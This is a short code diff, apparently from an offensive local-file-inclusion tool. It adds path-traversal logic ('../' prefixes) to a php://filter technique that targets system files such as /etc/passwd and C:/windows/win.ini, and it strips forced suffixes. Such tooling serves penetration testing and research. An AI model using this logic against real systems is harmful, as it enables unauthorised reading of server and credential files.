@@ -43,6 +43,12 @@ class PhpFilterTechnique(BaseTechnique):
         if cfg.os_type == 'windows' and wrapper_target == '/etc/passwd':
             wrapper_target = 'C:/windows/win.ini'
 
+        # Respect detected inclusion technique: prefer AP, fall back to RP
+        if cfg.found_move and not cfg.found_absolute:
+            import re as _re
+            rel = _re.sub(r'^[A-Za-z]:[\\/]', '', wrapper_target).lstrip('/')
+            wrapper_target = '../' * cfg.found_move + rel
+
         # Strip forced suffix from the target so include() re-appends it
         if cfg.suffix_ext and wrapper_target.endswith(cfg.suffix_ext):
             wrapper_target = wrapper_target[:-len(cfg.suffix_ext)]
